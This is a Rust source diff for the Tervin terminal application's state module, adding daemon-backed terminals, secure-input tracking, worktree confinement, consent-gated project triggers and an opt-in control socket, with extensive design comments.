+    pub fn write(&self, pane_id: &PaneId, data: &[u8]) -> Result<(), TerminalError> {
+        match self {
+            Self::InProcess { registry, .. } => Ok(registry.write(pane_id, data)?),
+            // The connection as it stands, never a fresh one. These name a pane the
+            // *held* connection opened, and a daemon that has just been connected to
+            // has never heard of it — so a reconnect here would turn "this window lost
+            // sight of your pane" into "no such pane", which is a stronger claim than
+            // anything was observed.
+            Self::Daemon(daemon) => Ok(daemon.current().write(pane_id, data)?),
+        }
+    }
+
+    pub fn resize(&self, pane_id: &PaneId, cols: u16, rows: u16) -> Result<(), TerminalError> {
+        match self {
+            Self::InProcess { registry, .. } => Ok(registry.resize(pane_id, cols, rows)?),
+            Self::Daemon(daemon) => Ok(daemon.current().resize(pane_id, cols, rows)?),
+        }
+    }
+
+    pub fn close(&self, pane_id: &PaneId) -> Result<(), TerminalError> {
+        match self {
+            Self::InProcess { registry, .. } => Ok(registry.close(pane_id)?),
+            Self::Daemon(daemon) => Ok(daemon.current().close(pane_id)?),
+        }
+    }
+
+    /// Which supervisor is in force, as the Environment surface reports it.
+    pub fn status(&self) -> SupervisorStatus {
+        match self {
+            Self::Daemon(daemon) => SupervisorStatus {
+                kind: SupervisorKind::Daemon,
+                socket: Some(daemon.socket.display().to_string()),
+                reason: None,
+                // Read rather than remembered, so this row cannot go on describing a
+                // connection that has since ended.
+                lost: daemon.current().connection_ended(),
+            },
+            Self::InProcess { reason, .. } => SupervisorStatus {
+                kind: SupervisorKind::Window,
+                socket: None,
+                reason: Some(reason.clone()),
+                lost: None,
+            },
+        }
+    }
+}
+
 /// Everything the application owns.
 pub struct AppState {
-    pub terminals: Arc<TerminalRegistry>,
+    /// Who owns the pseudo-terminals behind this session's panes.
+    ///
+    /// Not an `Arc<TerminalRegistry>` any more, and the difference is the point: the
+    /// registry may not be here at all. See [`Terminals`].
+    pub terminals: Terminals,
     pub panes: RwLock<HashMap<PaneId, PaneState>>,
+    /// Panes reading input they do not echo — a `sudo` prompt, `ssh`, `read -s`.
+    ///
+    /// Reported by the pty's own termios watcher; see `terminal_core::PtyEvent`. A set
+    /// of the panes holding one rather than a flag on [`PaneState`], because the
+    /// question is asked by callers that have no pane record to hand — a scrollback
+    /// write names a pane it is about to persist the screen of — and because the answer
+    /// for a pane not in it is the same as for a pane that has never existed.
+    ///
+    /// Not part of [`PaneState`] for one more reason worth stating: this outlives
+    /// nothing. It is cleared when the pane exits, and a pane that has gone is reading
+    /// nothing.
+    secure_input: RwLock<HashSet<PaneId>>,
     pub store: Arc<Store>,
     pub git: GitService,
     /// Project file index, backing `@path` completion and file search.
     pub files: FileIndex,
+    /// The project whose index has been asked for and not yet walked, when one has.
+    ///
+    /// `Some` means a walker thread is on it or about to be; `None` means there is
+    /// none, and the next request starts one. That is the whole of the queue —
+    /// [`crate::commands::reindex_project`] holds it for the two lines that read and
+    /// write it, and never across a walk.
+    ///
+    /// It exists because opening a project used to spawn a detached walker per call,
+    /// which was fine when the only callers were the palette and a `tervin://` link and
+    /// is not now that every cross-project `cd` in the focused pane reaches the same
+    /// body. Hopping between two repositories started one full-tree walk per hop with
+    /// nothing cancelling the last; with a slot, N hops cost at most two walks and the
+    /// second is the project the window ended up in.
+    pub(crate) index_pending: Mutex<Option<PathBuf>>,
     pub rules: Arc<RulesEngine>,
     pub agents: RwLock<RuntimeRegistry>,
     /// Tervin Rules as a permission arbiter, kept so an adapter registered later
     /// gets the same gate as the ones present at startup.
     arbiter: RwLock<Option<Arc<dyn PermissionArbiter>>>,
+    /// The agent profiles in force.
+    ///
+    /// Loaded from `agents.toml` at startup, rewritten by Settings, and replaced by
+    /// [`crate::config_watch`] when the file changes under a running Tervin — but only
+    /// ever by a file that parsed. A failed reload leaves this exactly as it was.
     pub profiles: RwLock<ProfileConfig>,
+    /// The terminal profiles in force.
+    ///
+    /// The same arrangement as `profiles` above and for the same reasons — loaded from
+    /// `terminals.toml` at startup, rewritten by Settings, replaced by
+    /// [`crate::config_watch`] only by a file that parsed — and a different file, because
+    /// what a pane runs and which agent account is authenticated have nothing to say to
+    /// each other.
+    ///
+    /// Named in full because `terminals` above is the live PTY registry: one is a set of
+    /// saved configurations, the other is the running sessions themselves.
+    pub terminal_profiles: RwLock<TerminalProfileConfig>,
     pub threads: RwLock<HashMap<ThreadId, ThreadRuntime>>,
+    /// Worktrees Tervin created for Threads and has not removed.
+    ///
+    /// Two jobs, and the second is the reason it is a registry rather than a field
+    /// on [`ThreadRuntime`]. It says where each Thread's edits go; and it is the
+    /// *only* thing that widens the project confinement, so a path outside the open
+    /// project is accepted by `git_status` and `fs_list_dir` exactly when Tervin
+    /// itself created it. Keyed on what was created rather than on what a path looks
+    /// like: `paths::worktrees_dir()` is a directory anyone can name, and "it is
+    /// shaped like one of ours" is a check a caller can satisfy by typing.
+    ///
+    /// An entry outlives its Thread when the worktree does. A Thread that stops with
+    /// uncommitted work keeps its checkout, and the reason it was kept — there is
+    /// work in there — is also the reason Review must still be able to look at it.
+    pub worktrees: RwLock<HashMap<ThreadId, ThreadWorktree>>,
     /// Directory large Block outputs spill to.
     pub spill_dir: PathBuf,
     /// The project the workspace is currently pointed at.
     pub project_root: Mutex<PathBuf>,
-    /// Warnings raised during startup, surfaced once in the UI.
+    /// Warnings the user should see, surfaced once each in the UI.
+    ///
+    /// Named for startup because that is where they began, and no longer only from
+    /// there: a config file that stops parsing while Tervin runs adds one here too, so
+    /// the reason is still available to anyone who opens the panel later rather than
+    /// only in the instant the event was emitted.
     pub startup_notices: RwLock<Vec<String>>,
     /// Agents the user started themselves in a pane, which Tervin observes but
     /// cannot drive.
@@ -87,11 +994,88 @@ pub struct AppState {
     pub color_scheme: Mutex<ColorSchemeState>,
     /// Commands agents ran, being turned into Blocks.
     pub agent_blocks: crate::agent_blocks::AgentBlocks,
+    /// Background work this session: index walks and retention prunes.
+    ///
+    /// Built before the rest of this struct, because the retention prune runs in
+    /// [`AppState::new`] before there is an `AppState` for it to report into — and a
+    /// task that had to wait for one would be a task recorded after its work was
+    /// over.
+    pub tasks: crate::tasks::Tasks,
+    /// What the user's shell offers, per prefix, directory and shell.
+    ///
+    /// `Arc` so a command can take a handle and hand it to the blocking pool without
+    /// carrying the whole of `AppState` along.
+    pub completions: Arc<CompletionCache>,
+    /// The system-wide chord that summons the window, and whether the OS took it.
+    ///
+    /// Here rather than in the settings table alone because the two answer different
+    /// questions: the table holds what the user chose, and this holds what is actually
+    /// registered right now. A stored chord that the OS refused is exactly the case
+    /// where they differ, and reading the setting to answer "is the hotkey live" would
+    /// report a capability from configuration. See [`crate::hotkey`].
+    pub hotkey: crate::hotkey::Hotkey,
+    /// The user's triggers, compiled.
+    ///
+    /// One `Arc` swapped as a whole rather than a set each pane holds a copy of: a
+    /// pane that kept its own copy would keep matching a pattern the user had just
+    /// deleted until it happened to be handed a new one, and there would be no single
+    /// answer to "what is running". Private, because a set written here without going
+    /// through [`AppState::save_triggers`] would be one that is running and nothing
+    /// remembers.
+    triggers: RwLock<Arc<ActiveTriggers>>,
+    /// The open project's own triggers, as `.tervin/triggers.toml` was last read.
+    ///
+    /// Kept beside the compiled set rather than only inside it because the two sets are
+    /// composed on every save: the user editing their own triggers must not delete the
+    /// project's, and reading the directory again on a keystroke to find out what they
+    /// were would be a directory walk per save.
+    ///
+    /// Re-read by [`AppState::reload_project_triggers`], which is called when the
+    /// project changes and when its `.tervin/` is answered about — not on a watch. A
+    /// `triggers.toml` edited under a running Tervin therefore keeps matching as it was
+    /// until one of those happens; what it cannot do is *run* anything, because the
+    /// edit changes the directory's fingerprint and [`AppState::project_consent`] reads
+    /// that fresh.
+    project_triggers: RwLock<Arc<Vec<Trigger>>>,
+    /// The last answer [`AppState::project_consent`] read, and when.
+    ///
+    /// See that method for why an answer that costs a directory walk is reused at all.
+    project_consent: Mutex<Option<(Instant, Consent)>>,
+    /// Trigger matches waiting for the Block they happened in to be written.
+    ///
+    /// Here rather than beside the builder that produced them, because the two ends of
+    /// this are in different places: a match arrives while a command is running and the
+    /// Block it anchors to only reaches the database when that command ends. See
+    /// [`crate::trigger_capture`].
+    pub captures: crate::trigger_capture::PendingCaptures,
+    /// Live tmux control-mode connections, and the map from the pane ids they minted
+    /// to the tmux panes behind them. [`AppState::pane_write`] and its siblings ask
+    /// here before the PTY registry, which is what lets a control-mode pane share the
+    /// UI's ordinary write path. See [`crate::tmux_cc`].
+    pub tmux_cc: crate::tmux_cc::TmuxCc,
+    /// The external control socket's listener, while one is running.
+    ///
+    /// `None` is the shipped default and the whole of the off state: no listener, no
+    /// socket file, nothing for another process to connect to. Held here rather than
+    /// derived from the stored setting because the two can differ — a bind that
+    /// failed, a toggle mid-session — and "is the socket live" has to be answered
+    /// from what is actually running. See [`crate::ctl`].
+    pub ctl: Mutex<Option<crate::ctl::CtlServer>>,
 }
 
 impl AppState {
-    /// Build application state, opening the local database.
+    /// Build application state with the panes owned by this process.
+    ///
+    /// In-process on purpose, and not as a fallback: a constructor that went looking for
+    /// a daemon would start one behind every test that builds state, and a daemon is by
+    /// definition a process that outlives its caller. Choosing the other arm is
+    /// [`AppState::with_terminals`], and [`crate::run`] is the one caller that does.
     pub fn new() -> anyhow::Result<Arc<Self>> {
+        Self::with_terminals(Terminals::in_process(NO_DAEMON_ASKED_FOR))
+    }
+
+    /// Build application state, opening the local database, with a chosen supervisor.
+    pub fn with_terminals(terminals: Terminals) -> anyhow::Result<Arc<Self>> {
         tervin_core::paths::ensure_dirs()?;
 
         let store = Arc::new(Store::open(&tervin_core::paths::workspace_db())?);
@@ -116,8 +1100,11 @@ impl AppState {
             .and_then(|v| v.parse::<u32>().ok())
             .unwrap_or(DEFAULT_RETENTION_DAYS);
         let mut notices = Vec::new();
+        // The registry exists before the state that owns it, because the first task
+        // Tervin performs is the prune immediately below.
+        let tasks = crate::tasks::Tasks::new();
         if retention > 0 {
-            match store.prune_events(retention) {
+            match crate::tasks::prune_history(&tasks, &store, retention) {
                 Ok(0) => {}
                 Ok(removed) => {
                     tracing::info!("pruned {removed} agent events older than {retention} days")
@@ -145,6 +1132,18 @@ impl AppState {
             }
         }
 
+        // Terminal profiles, the same way: read at startup, written on first run so the
+        // file exists to be edited, and a parse failure reported rather than swallowed.
+        let (terminal_profiles, terminal_error) = TerminalProfileConfig::load();
+        if let Some(err) = terminal_error {
+            notices.push(err);
+        }
+        if !TerminalProfileConfig::path().exists() {
+            if let Err(e) = terminal_profiles.save() {
+                notices.push(format!("Could not write the terminal profile file: {e}"));
+            }
+        }
+
         // Same for MCP: an empty file that explains itself beats a feature nobody
         // discovers because it has no visible surface.
         let mcp_path = agent_runtime::McpConfig::path();
@@ -153,6 +1152,19 @@ impl AppState {
         }
         if let (_, Some(error)) = agent_runtime::McpConfig::load() {
             notices.push(error);
+        }
+
+        // Triggers, compiled once here rather than per pane or per read.
+        //
+        // Every trigger that did not compile becomes a notice, for the reason a profile
+        // file that stops parsing does: a regular expression that was valid under the
+        // `regex` version Tervin shipped last and is not under this one would otherwise
+        // become a trigger that silently stopped firing, which is indistinguishable from
+        // a trigger whose output never arrived. Settings reports the same list when the
+        // set is saved; this is for the run where nobody opens Settings.
+        let (stored_triggers, unreadable) = read_triggers(&store);
+        if let Some(sentence) = unreadable {
+            notices.push(sentence);
         }
 
         let spill_dir = tervin_core::paths::data_dir().join("blocks");
@@ -168,33 +1180,79 @@ impl AppState {
             .filter(|p| p.is_dir())
             .unwrap_or_else(default_project_root);
 
+        // The project's own triggers are compiled alongside the user's, after them, so
+        // one `RegexSet` answers "which of these matched" for both kinds in one pass and
+        // the user's own are the ones that fit when the compiled cap is reached.
+        //
+        // Only the problems from the user's own set become notices. A project trigger
+        // that does not compile is the mistake of whoever committed it, and the person
+        // reading the rail has just cloned their repository — the argument
+        // `WorkspaceDirectory.tsx` makes for being a panel rather than a dialog. Those
+        // are reported there, by `workspace_dir`.
+        let project_triggers = block_engine::workspace_dir::discover(&project_root).triggers();
+        let (compiled, problems) = compile_composed(&stored_triggers, &project_triggers);
+        for problem in problems
+            .iter()
+            .filter(|p| p.source == block_engine::TriggerSource::Global)
+        {
+            notices.push(problem.sentence());
+        }
+        let triggers = ActiveTriggers {
+            compiled: Arc::new(compiled),
+            problems,
+        };
+
         let state = Arc::new(Self {
-            terminals: Arc::new(TerminalRegistry::new()),
+            terminals,
             panes: RwLock::new(HashMap::new()),
+            secure_input: RwLock::new(HashSet::new()),
             store,
             git: GitService::new(),
             files: FileIndex::new(),
+            index_pending: Mutex::new(None),
             rules: rules.clone(),
             // Populated below, once the arbiter can reference the finished state.
             agents: RwLock::new(RuntimeRegistry::new(None)),
             arbiter: RwLock::new(None),
             profiles: RwLock::new(profiles),
+            terminal_profiles: RwLock::new(terminal_profiles),
             threads: RwLock::new(HashMap::new()),
+            worktrees: RwLock::new(HashMap::new()),
             spill_dir,
             project_root: Mutex::new(project_root),
             startup_notices: RwLock::new(notices),
             pane_agents: crate::pane_agents::PaneAgents::new(),
             color_scheme: Mutex::new(ColorSchemeState::default()),
             agent_blocks: crate::agent_blocks::AgentBlocks::new(),
+            tasks,
+            completions: Arc::new(CompletionCache::new()),
+            // Nothing registered until `hotkey::restore` has asked the OS and been
+            // answered, which happens in `run`'s setup rather than here: this type is
+            // built before there is an app handle to register through.
+            hotkey: crate::hotkey::Hotkey::default(),
+            triggers: RwLock::new(Arc::new(triggers)),
+            project_triggers: RwLock::new(Arc::new(project_triggers)),
+            project_consent: Mutex::new(None),
+            captures: crate::trigger_capture::PendingCaptures::default(),
+            tmux_cc: crate::tmux_cc::TmuxCc::new(),
+            // Off until something reads the stored setting and starts one — which is
+            // `crate::run` and the Settings toggle, never this constructor. A test
+            // building state must not open a socket another process could write to.
+            ctl: Mutex::new(None),
         });
 
         // Build the file index off the startup path: walking a large project takes
         // long enough to delay the first window paint.
+        //
+        // As a task rather than only a log line, because this is the one piece of
+        // startup work a user can notice — completion is empty until it finishes, and
+        // on a large tree that is long enough to look broken.
         {
             let files = state.files.clone();
             let root = state.project_root();
+            let indexing = Arc::clone(&state);
             std::thread::spawn(move || {
-                let snapshot = files.rebuild(&root);
+                let snapshot = crate::tasks::index_project(&indexing.tasks, &files, &root);
                 tracing::info!(
                     "indexed {} files and {} directories in {}ms{}",
                     snapshot.file_count(),
@@ -217,6 +1275,18 @@ impl AppState {
             store: state.store.clone(),
         });
         *state.agents.write() = RuntimeRegistry::new(Some(arbiter.clone()));
+        // Endpoints the user added by hand, which `agents.toml` holds the address of.
+        // Reading them back here is the half that makes them survive a restart: a
+        // registry built without them has never heard of an endpoint the user added.
+        // Cloned rather than read in place, so the two locks are never held at once.
+        //
+        // `tests/config_reload.rs`'s `an_endpoint_already_in_agents_toml_is_registered_at_startup`
+        // is what holds this line. The tests in `agent-runtime` that prove the file
+        // round-trips build their own registry and call this themselves, so they mirror
+        // these two lines rather than run them, and deleting the pair left every one of
+        // them green while the endpoint was once again gone on the next launch.
+        let saved_endpoints = state.profiles.read().endpoints.clone();
+        state.agents.write().apply_saved_endpoints(&saved_endpoints);
         *state.arbiter.write() = Some(arbiter);
 
         Ok(state)
@@ -230,6 +1300,30 @@ impl AppState {
             .flatten()
             .and_then(|v| v.parse().ok())
             .unwrap_or(DEFAULT_RETENTION_DAYS)
+    }
+
+    /// Record that a pane started, or stopped, reading input it does not echo.
+    ///
+    /// Returns whether this changed the answer, so a caller can announce a transition
+    /// without keeping a second copy of the state to compare against. The pty already
+    /// reports edges only; this makes the host's own record idempotent as well, which
+    /// matters on the daemon path — an attach is told the state of a pane already
+    /// holding one, and that arrival is not a new edge.
+    pub fn set_secure_input(&self, pane_id: &PaneId, active: bool) -> bool {
+        let mut held = self.secure_input.write();
+        if active {
+            held.insert(pane_id.clone())
+        } else {
+            held.remove(pane_id)
+        }
+    }
+
+    /// Whether this pane is reading input it does not echo.
+    ///
+    /// The question every gate in this crate asks before it persists a pane's screen or
+    /// hands its keystrokes to anything else.
+    pub fn is_secure_input(&self, pane_id: &PaneId) -> bool {
+        self.secure_input.read().contains(pane_id)
     }
 
     /// The permission arbiter, for adapters registered after startup.
@@ -250,6 +1344,99 @@ impl AppState {
         self.project_root.lock().clone()
     }
 
+    /// Whether a project index walk has been asked for and not yet finished.
+    ///
+    /// Nothing in the application reads this. It exists because the walker queue is
+    /// otherwise unobservable from outside the crate, and the claim worth making about
+    /// it — two project changes in a row leave the index describing the second — cannot
+    /// be made without knowing when the walker has retired. `tests/project_root_follows.rs`
+    /// is the caller. A test that instead slept and hoped would be asserting the
+    /// machine's speed.
+    pub fn index_is_walking(&self) -> bool {
+        self.index_pending.lock().is_some()
+    }
+
+    /// The single door for pane input: tmux control-mode panes first, then whoever
+    /// owns the PTYs.
+    ///
+    /// The order matters and the router lives here rather than in either registry,
+    /// because neither may know the other exists: the PTY registry holds concrete
+    /// sessions this process (or the daemon) spawned, and a control-mode pane has no
+    /// PTY on this machine at all — its id resolves only in [`crate::tmux_cc`]. One
+    /// method means one place the precedence is decided, instead of three commands
+    /// each deciding it again.
+    pub fn pane_write(&self, pane_id: &PaneId, data: &[u8]) -> anyhow::Result<()> {
+        if let Some(result) = self.tmux_cc.write(pane_id.as_str(), data) {
+            return Ok(result?);
+        }
+        Ok(self.terminals.write(pane_id, data)?)
+    }
+
+    /// See [`AppState::pane_write`] for why the control-mode host is asked first.
+    pub fn pane_resize(&self, pane_id: &PaneId, cols: u16, rows: u16) -> anyhow::Result<()> {
+        if let Some(result) = self.tmux_cc.resize(pane_id.as_str(), cols, rows) {
+            return Ok(result?);
+        }
+        Ok(self.terminals.resize(pane_id, cols, rows)?)
+    }
+
+    /// See [`AppState::pane_write`] for why the control-mode host is asked first.
+    /// Closing a control-mode pane unmaps it and deliberately kills nothing — the
+    /// session is tmux's, and it keeps running for the next attach.
+    pub fn pane_close(&self, pane_id: &PaneId) -> anyhow::Result<()> {
+        if self.tmux_cc.close(pane_id.as_str()) {
+            return Ok(());
+        }
+        Ok(self.terminals.close(pane_id)?)
+    }
+
+    /// The pane registry as `list-panes` on the control socket reports it.
+    ///
+    /// One row per record, each field an observation this process actually made:
+    /// the cwd is the builder's (OSC 7 or the spawn request), the title is the last
+    /// OSC 0/2 or absent, and `alive` is three-valued because the facts are —
+    /// `Some(true)` is a child whose exit would have been delivered here and has not
+    /// been, `Some(false)` is an exit this process watched, and `None` is a pane
+    /// whose supervisor went away, about which nothing was observed and nothing is
+    /// claimed. Collected under one read of the lock so a row is never half of two
+    /// moments.
+    pub fn ctl_pane_rows(&self) -> Vec<crate::ctl::PaneRow> {
+        self.panes
+            .read()
+            .iter()
+            .map(|(id, pane)| crate::ctl::PaneRow {
+                id: id.to_string(),
+                title: pane.title.clone(),
+                cwd: pane.builder.cwd().to_string(),
+                alive: if pane.supervisor_lost.is_some() {
+                    None
+                } else {
+                    Some(!pane.exited)
+                },
+                supervisor_lost: pane.supervisor_lost.clone(),
+            })
+            .collect()
+    }
+
+    /// The directories outside the open project that path-taking commands accept.
+    ///
+    /// Read as a snapshot rather than held, because the confinement check
+    /// canonicalises each root and that touches the filesystem — doing it under the
+    /// registry lock would put a `stat` per Thread in the way of every Thread that
+    /// wanted to start.
+    pub fn worktree_roots(&self) -> Vec<PathBuf> {
+        self.worktrees
+            .read()
+            .values()
+            .map(|w| w.path.clone())
+            .collect()
+    }
+
+    /// The worktree a Thread's edits go to, if it has one of its own.
+    pub fn thread_worktree(&self, id: &ThreadId) -> Option<ThreadWorktree> {
+        self.worktrees.read().get(id).cloned()
+    }
+
     /// How shell integration reaches a new pane.
     ///
     /// Automatic by default, because a product whose main feature needs manual
@@ -262,8 +1449,208 @@ impl AppState {
         }
     }
 
+    /// What the user's own shell offers for `line`, with the degradation said once.
+    ///
+    /// The body of [`crate::commands::shell_complete`], less the Tauri wrapper and the
+    /// stored `--help` setting the wrapper reads. It is a method rather than inline
+    /// there because "one notice however many keystrokes" is a claim about state, and
+    /// the only way to assert it is to hold the state and ask it afterwards.
+    ///
+    /// `shell_program` is passed rather than read from `$SHELL` for the reason the
+    /// layers below give: a test that needs a shell with no driver would otherwise have
+    /// to write `$SHELL` into the process environment while other threads are spawning
+    /// children off it, which is a data race and not a test.
+    ///
+    /// The notice is recorded here and not in [`CompletionCache`], which files answers
+    /// and knows nothing about what the user has been told; and it is recorded on every
+    /// request rather than on the first, because [`Self::notice`] is what makes it once.
+    pub fn shell_completions(
+        &self,
+        shell_program: &str,
+        line: &str,
+        cwd: &Path,
+        help: HelpParsing,
+        timeout: Duration,
+    ) -> Result<ShellCompletions, CompletionError> {
+        let answer = self.completions.complete_as_shell(
+            shell_program,
+            line,
+            cwd,
+            &current_search_path(),
+            help,
+            timeout,
+        )?;
+        if let Some(undrivable) = &answer.undrivable {
+            self.notice(undrivable.notice());
+        }
+        Ok(answer.completions)
+    }
+
+    /// The shell there is no completion driver for, when the user runs one.
+    ///
+    /// Read by `commands::environment` so Settings can state the degradation to someone
+    /// who never opens the completion menu — which is the half of §3.2's criterion the
+    /// menu's own sentence cannot meet. Recording as it reads is deliberate: the two
+    /// callers say the same sentence, [`Self::notice`] keeps it to one line, and a
+    /// reader that had to be paired with a writer at every call site would eventually
+    /// be called without one.
+    ///
+    /// This resolves `$SHELL` rather than observing a completion, and that direction is
+    /// the honest one: "there is no driver for nu" is a fact about Tervin's own code and
+    /// needs no evidence, while `Supported` still comes only from a listing that
+    /// actually arrived. Nothing here upgrades anything.
+    ///
+    /// **`commands::environment` is called by a great deal more than startup** — every
+    /// shell-integration install, every alias reload, every project opened — and this
+    /// records unconditionally on each one, which is safe here only because
+    /// [`Self::notice`] refuses a string it already holds. The other half of "once" is
+    /// the UI's: `startup_notices` is a record and not a queue, so a rail that re-took
+    /// every sentence the backend still holds would undo a dismissal on the next press
+    /// of any button in Settings. `store.ts`'s `dismissedNotices` is what keeps it
+    /// dismissed; nothing is signalled back here, because a user having read a sentence
+    /// does not make it untrue.
+    pub fn completion_degradation(&self) -> Option<UndrivableShell> {
+        let undrivable = completion::completion_shell(&current_search_path()).err()?;
+        self.notice(undrivable.notice());
+        Some(undrivable)
+    }
+
+    /// The trigger set in force, as a snapshot.
+    ///
+    /// An `Arc` clone rather than a guard, so the caller that is about to scan a chunk
+    /// of output holds nothing while it does: a read lock held across a scan would put
+    /// every pane's output behind a user editing their triggers.
+    pub fn triggers(&self) -> Arc<ActiveTriggers> {
+        Arc::clone(&self.triggers.read())
+    }
+
+    /// Store a trigger set and put the compiled result in force.
+    ///
+    /// The order is the guarantee. Written first, so a store that refused the write
+    /// leaves the previously compiled set matching output rather than swapping in one
+    /// the next launch will not remember — a trigger that fires until Tervin restarts
+    /// and then stops is worse than a save that failed and said so.
+    ///
+    /// Compiling never fails, because [`CompiledTriggers::compile`] does not: a set
+    /// with one bad pattern in it is what a set looks like while someone is typing one,
+    /// and the right outcome is the rest of it running and the bad one named.
+    pub fn save_triggers(&self, triggers: &[Trigger]) -> Result<Arc<ActiveTriggers>, StoreError> {
+        write_triggers(&self.store, triggers)?;
+        // Composed with the project's, which this call did not touch and must not drop:
+        // the user editing their own triggers is not an answer about the directory, and
+        // a save that quietly took the project's set out of force would be one.
+        let project = self.project_triggers();
+        Ok(self.put_in_force(triggers, &project))
+    }
+
+    /// Record on every pane a lost connection was carrying that this window has lost it.
+    ///
+    /// Answers with the panes it actually marked, which is what has to be told and no
+    /// more: a pane closed between the disconnection and this call is one nothing is
+    /// drawing, and an event for it would reach a component that does not exist. The
+    /// reason is the connection's own and identical across them, because that is what
+    /// ended — no pane here was observed doing anything.
+    ///
+    /// Separate from the emitting half in `commands` so this is drivable without a
+    /// window: `tests/daemon_failure_modes.rs` kills a real daemon and reads the result
+    /// out of this map, which is a stronger claim than an event having been sent.
+    pub fn note_supervisor_lost(&self, lost: &terminal_core::Disconnect) -> Vec<PaneId> {
+        let mut panes = self.panes.write();
+        lost.panes
+            .iter()
+            .filter_map(|pane_id| {
+                let pane = panes.get_mut(pane_id)?;
+                pane.supervisor_lost = Some(lost.reason.clone());
+                Some(pane_id.clone())
+            })
+            .collect()
+    }
+
+    /// The project's own triggers, as `.tervin/triggers.toml` was last read.
+    pub fn project_triggers(&self) -> Arc<Vec<Trigger>> {
+        Arc::clone(&self.project_triggers.read())
+    }
+
+    /// Read the open project's `.tervin/triggers.toml` again and put the result in force.
+    ///
+    /// Called when the project changes and when its directory is answered about, which
+    /// are the two moments the set on disk and the set matching output have a reason to
+    /// differ: a different project has a different file, and somebody who has just read
+    /// a listing and pressed a button should have exactly what they read in force.
+    ///
+    /// Reading is all this does. Nothing here starts anything — `block-engine`'s
+    /// `no_route_here_writes_or_runs_anything` is the check that keeps that true — and
+    /// a trigger arriving in the compiled set is not a trigger that may run a command;
+    /// see [`AppState::project_consent`].
+    pub fn reload_project_triggers(&self) -> Arc<ActiveTriggers> {
+        let project = block_engine::workspace_dir::discover(&self.project_root()).triggers();
+        // The answer belongs to the directory, and the directory has just been read
+        // again; keeping the previous one would answer for bytes nobody looked at.
+        *self.project_consent.lock() = None;
+        let (stored, _) = read_triggers(&self.store);
+        *self.project_triggers.write() = Arc::new(project.clone());
+        self.put_in_force(&stored, &project)
+    }
+
+    /// Compile both sets together, swap them in, and hand them to every open pane.
+    fn put_in_force(&self, global: &[Trigger], project: &[Trigger]) -> Arc<ActiveTriggers> {
+        let (compiled, problems) = compile_composed(global, project);
+        let active = Arc::new(ActiveTriggers {
+            compiled: Arc::new(compiled),
+            problems,
+        });
+        *self.triggers.write() = Arc::clone(&active);
+
+        // Every pane that is already open, not only the ones spawned after this. A
+        // builder scans with the set it was handed, so a pane opened before the edit
+        // would otherwise keep firing a trigger the user had just deleted for as long
+        // as it stayed open — and there would be no single answer to what is running.
+        for pane in self.panes.write().values_mut() {
+            pane.builder.set_triggers(Arc::clone(&active.compiled));
+        }
+        active
+    }
+
+    /// What the user has said about the open project's `.tervin/`, for the bytes that
+    /// are there now.
+    ///
+    /// This is the gate on a project trigger's `run` and `start_thread` actions, and it
+    /// is asked when one of them is about to be dispatched rather than when the trigger
+    /// was loaded. That is the difference between a `git pull` turning a committed
+    /// command off within the second and turning it off at the next launch: consent is
+    /// recorded against a fingerprint of every file in `.tervin/`, so re-reading the
+    /// directory is what notices the rewrite.
+    ///
+    /// The answer is reused for [`PROJECT_CONSENT_TTL`] because reading it costs that
+    /// walk and this is asked on the path a match takes. What the window can cost is
+    /// bounded and worth stating: within it, a trigger that was already compiled and
+    /// already consented to can still dispatch the command it was consented to. It
+    /// cannot dispatch a new one — a rewritten file's triggers are not in force until
+    /// [`reload_project_triggers`](Self::reload_project_triggers) reads them, and by
+    /// then the answer has gone stale.
+    pub fn project_consent(&self) -> Consent {
+        let mut cached = self.project_consent.lock();
+        if let Some((read_at, answer)) = cached.as_ref() {
+            if read_at.elapsed() < PROJECT_CONSENT_TTL {
+                return answer.clone();
+            }
+        }
+        let answer = project_consent(&self.store, &self.project_root());
+        *cached = Some((Instant::now(), answer.clone()));
+        answer
+    }
+
+    /// Record something the user should be told, once.
+    ///
+    /// The same sentence twice says nothing the first one did not, and this list is
+    /// no longer only written at startup: a config file that keeps failing to parse
+    /// produces the identical message on every save until it is fixed.
     pub fn notice(&self, message: impl Into<String>) {
-        self.startup_notices.write().push(message.into());
+        let message = message.into();
+        let mut notices = self.startup_notices.write();
+        if !notices.contains(&message) {
+            notices.push(message);
+        }
     }
 }
 
@@ -281,6 +1668,235 @@ pub const RETENTION_KEY: &str = "history.retention_days";
 
 /// Key under which the last opened project is remembered.
 pub const LAST_PROJECT_KEY: &str = "last_project_root";
+
+// ------------------------------------------------------------------ triggers
+
+/// Where the user's own trigger set is stored.
+///
+/// The settings table rather than a fourth file beside `agents.toml`,
+/// `terminals.toml` and `mcp.json`. Those three are watched by
+/// [`crate::config_watch`] because they are files a person opens in an editor, and a
+/// file exists for them so that editing by hand is possible at all. A trigger set is
+/// authored in Settings against a sample of real output, so a file would add a second
+/// place for the same data to be edited, a watcher to keep it in step, and a parse
+/// error to report — for a surface nobody would type into.
+///
+/// `.global` because a project's own triggers are a different set with a different
+/// rule: they arrive with `git clone` and need consent before anything they name can
+/// run. This key holds only what the user wrote on this machine.
+pub const TRIGGERS_KEY: &str = "triggers.global";
+
+/// Whether the external control socket is served. Settings-table row, `"on"` to serve.
+///
+/// An absent row is off: the socket is a way for any process running as this user to
+/// put text at a prompt, so it exists only after the user has said so, and a fresh
+/// profile has said nothing. Everything the row can say beyond `"on"` — `"off"`, a
+/// value from a later version this build cannot read — is also off, because the open
+/// state is the one that must never be reached by accident.
+pub const CTL_KEY: &str = "ctl.enabled";
+
+/// The trigger set in force: what compiled, and what did not.
+///
+/// Both halves behind one lock and swapped together, because they are one answer. A
+/// panel that read the compiled set from here and recompiled the stored set for itself
+/// to find the problems could show a trigger as running that is not — and the
+/// discrepancy would appear exactly when a pattern stopped compiling, which is the case
+/// the report exists for.
+pub struct ActiveTriggers {
+    /// What a pane's scanner matches against.
+    ///
+    /// An `Arc` because every open pane's [`BlockBuilder`] holds this same set while it
+    /// scans, and one compiled `RegexSet` per pane would be both the memory and the
+    /// question "which of them is running" multiplied by however many panes are open.
+    pub compiled: Arc<CompiledTriggers>,
+    /// Every trigger the set holds that is not in `compiled`, and why. Enabled and
+    /// broken, not switched off: a trigger the user turned off is absent from both.
+    pub problems: Vec<TriggerProblem>,
+}
+
+/// The stored trigger set, and the sentence to say when it could not be read.
+///
+/// A stored value that does not parse yields an empty set and a reason rather than an
+/// error, for the reason `agents.toml` does: a database written by a later version, or
+/// truncated, must not stop Tervin from opening. It must also not be reported as "you
+/// have no triggers" — which is why the reason comes back rather than being logged.
+pub fn read_triggers(store: &Store) -> (Vec<Trigger>, Option<String>) {
